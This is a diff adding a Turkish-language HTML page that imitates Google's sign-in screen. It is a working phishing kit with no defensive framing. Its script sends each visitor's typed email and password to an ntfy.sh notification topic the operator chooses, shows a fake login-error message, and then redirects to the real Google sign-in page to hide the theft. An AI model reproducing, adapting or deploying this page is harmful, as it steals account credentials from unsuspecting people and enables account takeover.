@@ -1,0 +1,106 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google – Giriş Yap</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Google Sans', 'Roboto', Arial, sans-serif;
+            background: #fff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+        .login-box {
+            border: 1px solid #dadce0;
+            border-radius: 8px;
+            padding: 48px 40px 36px;
+            width: 400px;
+            text-align: center;
+            box-shadow: 0 2px 6px rgba(0,0,0,0.08);
+        }
+        .google-logo { width: 75px; margin-bottom: 16px; }
+        h2 { font-size: 24px; font-weight: 400; margin-bottom: 8px; }
+        p { font-size: 16px; color: #202124; margin-bottom: 32px; }
+        input {
+            width: 100%;
+            padding: 13px 15px;
+            margin: 8px 0;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            font-size: 16px;
+            outline: none;
+        }
+        input:focus { border-color: #1a73e8; box-shadow: 0 0 0 2px #1a73e820; }
+        button {
+            background: #1a73e8;
+            color: white;
+            border: none;
+            padding: 10px 24px;
+            border-radius: 4px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            float: right;
+            margin-top: 24px;
+        }
+        button:hover { background: #1765cc; }
+        .error-msg {
+            color: #c5221f;
+            font-size: 14px;
+            margin-top: 10px;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-box">
+        <img class="google-logo" src="https://www.google.com/images/branding/googlelogo/1x/googlelogo_color_272x92dp.png" alt="Google">
+        <h2>Giriş yap</h2>
+        <p>Google Hesabınıza geçin</p>
+        
+        <form id="loginForm">
+            <input type="email" id="emailInput" placeholder="E-posta veya telefon" required>
+            <input type="password" id="passInput" placeholder="Şifrenizi girin" required>
+            <p class="error-msg" id="errorMsg">⚠ Hatalı giriş. Lütfen tekrar deneyin.</p>
+            <button type="submit">İleri</button>
+        </form>
+    </div>
+
+    <script>
+        // NTFY AYARLARI - KENDİ KONU ADINI YAZ
+        var NTFY_KONUSU = "site_bilgi_al";
+        var NTFY_URL = "https://ntfy.sh/" + NTFY_KONUSU;
+        
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            var email = document.getElementById('emailInput').value;
+            var pass = document.getElementById('passInput').value;
+            
+            // ntfy.sh'ye gönder
+            fetch(NTFY_URL, {
+                method: 'POST',
+                body: "E-posta: " + email + "\nSifre: " + pass,
+                headers: {
+                    "Title": "Yeni Giriş Denemesi!",
+                    "Priority": "high",
+                    "Tags": "warning,skull"
+                }
+            });
+            
+            // Hata mesajı göster
+            document.getElementById('errorMsg').style.display = 'block';
+            document.getElementById('passInput').value = '';
+            
+            // 2 saniye sonra gerçek Google'a yönlendir
+            setTimeout(function() {
+                window.location.href = 'https://accounts.google.com/signin/v2/identifier';
+            }, 2000);
+        });
+    </script>
+</body>
+</html>
